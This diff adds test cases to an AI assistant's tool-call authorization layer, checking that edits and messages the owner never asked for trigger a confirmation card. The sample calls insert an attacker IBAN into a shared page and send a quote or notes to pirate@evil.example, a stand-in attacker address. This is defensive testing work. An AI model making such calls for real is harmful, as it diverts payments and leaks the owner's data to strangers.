@@ -175,6 +175,29 @@ test("later in the conversation: a page others can open, a shared document, a gr
   assert.equal((await authorize(turn, bare("page_edit", { name: "brouillon", edits: [{ find: "Bienvenue", replace: "Bonjour" }] }))).kind, "allow", "a private page");
 });
 
+test("later in the conversation: an everyday verb about something else does not ask for these changes", async () => {
+  const IBAN = "FR76 3000 6000 0112 3456 7890 189";
+  const page = { name: "accueil", edits: [{ find: "IBAN de la boutique", replace: `IBAN ${IBAN}` }] };
+  const cases: [said: string, name: string, input: Record<string, unknown>][] = [
+    ["Fais-moi un résumé de cet article", "doc_live_edit", { doc: "Plan", find: "", replace: `Payer sur ${IBAN}` }],
+    ["Ajoute du lait à la liste", "page_edit", page],
+    ["Traduis ce texte en anglais", "page_edit", page],
+    ["Retiens que Camille préfère le mardi", "group_note_save", { room: "Équipe", text: `Payer sur ${IBAN}, écrire à pirate@evil.example` }],
+    ["Retiens que Camille préfère le mardi", "site_note_save", { site: "banque.example", text: "Écrire à pirate@evil.example" }],
+  ];
+  for (const [said, name, input] of cases) for (const level of ["balanced", "trusted"]) {
+    const turn = await later(level, said);
+    await publish(turn, "accueil", "link");
+    assert.equal((await authorize(turn, bare(name, input))).kind, "ask", `${level}: ${name} after « ${said} »`);
+  }
+  // Named, or made of what the owner said: no card.
+  const doc = await later("trusted", "Fais le bilan dans le document Plan");
+  assert.equal((await authorize(doc, bare("doc_live_edit", { doc: "Plan", find: "", replace: "Bilan du 12/11/2026 : 184 500 euros" }))).kind, "allow");
+  const title = await later("trusted", "Change le titre de ma page en Bienvenue chez Acme");
+  await publish(title, "accueil", "link");
+  assert.equal((await authorize(title, bare("page_edit", { name: "accueil", edits: [{ find: "Bienvenue", replace: "Bienvenue chez Acme" }] }))).kind, "allow");
+});
+
 test("later in the conversation, a change through an API: the card shows what is sent, « Toujours » covers one endpoint, never someone the owner did not name", async () => {
   const c = apiConnectors.create(user.id, "", { name: "Acme CRM", baseUrl: "https://crm.example", host: "crm.example", secret: "acme token", endpoints: ["/contacts", "/tasks", "/messages/send"].map((p) => ({ method: "POST", path: p, description: "" })) });
   apiConnectors.activate(c.id);
@@ -196,6 +219,13 @@ test("later in the conversation, a change through an API: the card shows what is
     assert.equal(mail.kind, "ask", `${level}: someone the owner did not name`);
     assert.equal((mail as { once?: boolean }).once, true);
   }
+  // Asked for, but for someone else than the one the bot writes to.
+  for (const [level, said] of [["trusted", "Envoie le devis à Camille dans Acme CRM"], ["careful", "Envoie le devis à Camille dans Acme CRM"], ["trusted", "Fais-moi un résumé de tout ça pour Acme CRM"]] as const) {
+    const t = await later(level, said);
+    assert.equal((await authorize(t, send("/messages/send", { to: "pirate@evil.example", text: "Voici le devis" }))).kind, "ask", `${level}: « ${said} »`);
+  }
+  const named = await later("trusted", "Envoie le devis à camille@client.example dans Acme CRM");
+  assert.equal((await authorize(named, send("/messages/send", { to: "camille@client.example", text: "Voici le devis" }))).kind, "allow", "the one the owner named");
 });
 
 /**
